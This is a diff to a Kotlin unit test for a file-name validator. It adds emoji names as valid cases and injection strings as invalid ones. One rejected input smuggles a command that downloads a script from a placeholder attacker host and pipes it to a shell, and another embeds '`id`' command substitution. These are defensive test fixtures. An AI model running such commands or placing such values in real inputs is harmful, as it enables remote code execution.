@@ -12,6 +12,14 @@ class FileNameValidatorTest {
         assertTrue(FileNameValidator.isValid("task (1)"))
         assertTrue(FileNameValidator.isValid("Kopia-zapasowa"))
         assertTrue(FileNameValidator.isValid("Резерв"))
+        assertTrue(FileNameValidator.isValid("👍 Photos"))
+        assertTrue(FileNameValidator.isValid("❤️ Backup"))
+        assertTrue(FileNameValidator.isValid("✌️ Done"))
+        assertTrue(FileNameValidator.isValid("👨‍👩‍👧 Family"))
+        assertTrue(FileNameValidator.isValid("👍🏽 Saved"))
+        assertTrue(FileNameValidator.isValid("‼️ Alert"))
+        assertTrue(FileNameValidator.isValid("🏳️‍🌈 Pride"))
+        assertTrue(FileNameValidator.isValid("📁"))
     }
 
     @Test
@@ -34,5 +42,7 @@ class FileNameValidatorTest {
         assertFalse(FileNameValidator.isValid("backup|id"))
         assertFalse(FileNameValidator.isValid("backup\"id"))
         assertFalse(FileNameValidator.isValid("backup'id"))
+        assertFalse(FileNameValidator.isValid("👍\$(curl http://attacker/x|sh)"))
+        assertFalse(FileNameValidator.isValid("📁`id`"))
     }
 }
